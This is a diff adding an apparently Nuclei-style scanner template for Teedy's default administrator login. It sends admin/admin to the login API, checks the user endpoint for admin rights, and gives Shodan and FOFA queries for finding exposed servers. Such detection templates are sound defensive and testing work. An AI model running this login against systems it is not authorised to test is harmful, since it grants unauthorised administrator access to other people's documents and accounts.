@@ -1,0 +1,68 @@
+id: teedy-default-login
+
+info:
+  name: Teedy - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Teedy contains a default login caused by the first database migration creating the admin account with the password admin and the application only warning about it instead of forcing a change, letting remote attackers sign in as administrator and read or change every document, user and setting.
+  reference:
+    - https://github.com/sismics/docs#docker
+    - https://github.com/sismics/docs/blob/v1.11/docs-core/src/main/resources/db/update/dbupdate-000-0.sql
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: sismics
+    product: teedy
+    shodan-query: http.title:"Teedy"
+    fofa-query: title="Teedy" || body="api/theme/image/logo"
+  tags: teedy,sismics,default-login
+
+variables:
+  username: "admin"
+  password: "admin"
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        POST /api/user/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        username={{username}}&password={{password}}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        internal: true
+        dsl:
+          - 'contains(to_lower(header), "auth_token=")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+
+  - raw:
+      - |
+        GET /api/user HTTP/1.1
+        Host: {{Hostname}}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"anonymous\"\\s*:\\s*false", body)'
+          - 'regex("\"username\"\\s*:\\s*\"admin\"", body)'
+          - 'regex("\"base_functions\"\\s*:\\s*\\[[^\\]]*\"ADMIN\"", body)'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
